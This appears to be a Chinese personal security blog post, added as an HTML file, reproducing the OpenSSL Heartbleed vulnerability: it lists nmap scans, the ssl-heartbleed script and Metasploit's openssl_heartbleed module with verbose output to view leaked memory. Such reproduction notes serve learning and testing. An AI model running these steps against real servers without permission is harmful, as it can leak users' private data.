@@ -1,0 +1,42 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>openssl心脏滴血漏洞 - VernonFY</title>
+<link rel="stylesheet" href="../style.css">
+</head>
+<body>
+<div class="wrap">
+<header class="site">
+<h1><a href="../index.html">VernonFY</a></h1>
+<p>笔记与心得</p>
+<nav><a href="../index.html">首页</a><a href="../attack-map/index.html">全球黑客攻击动态</a></nav>
+</header>
+<article class="post"><h1>openssl心脏滴血漏洞</h1><div class="meta">2022-05-25<span class="tag">openssl</span><span class="tag">漏洞复现</span></div><h2>openssl心脏滴血漏洞</h2>
+<p>心脏出血漏洞”是指openssl这个开源软件中的一个漏洞，因为该软件使用到一个叫做heartbeat(中文名称为心跳)的扩展，恰恰是这个扩展出现了问题，所以才将这个漏洞形象的称为“心脏出血”；</p>
+<h2>影响范围</h2>
+<p>OpenSSL 1.0.1版本</p>
+<h2>漏洞复现</h2>
+<p>nmap -O xxxxx 查看开放端口</p>
+<p>nmap xxxx --script=vuln</p>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<p>nmap -sV -p 8443 --script ssl-heartbleed.nse xxxxxx</p>
+<h3>msf</h3>
+<pre><code>search heartbleed
+
+use uxiliary/scanner/ssl/openssl_heartbleed
+
+</code></pre>
+<pre><code>设置一下verbose，让verbose为true这样我们才可以看到泄露的64kb数据
+
+set  verbose true
+</code></pre>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<p>可以看到一些泄露的数据，假如这是被攻击端正在输入一些私密的数据，我们就有可能获取到这些数据了。</p><p><a href="../index.html">&larr; 返回首页</a> · <a href="../attack-map/index.html">全球黑客攻击动态</a></p></article>
+<footer class="site">VernonFY · <a href="https://vernonfy.github.io/">vernonfy.github.io</a></footer>
+</div>
+</body>
+</html>
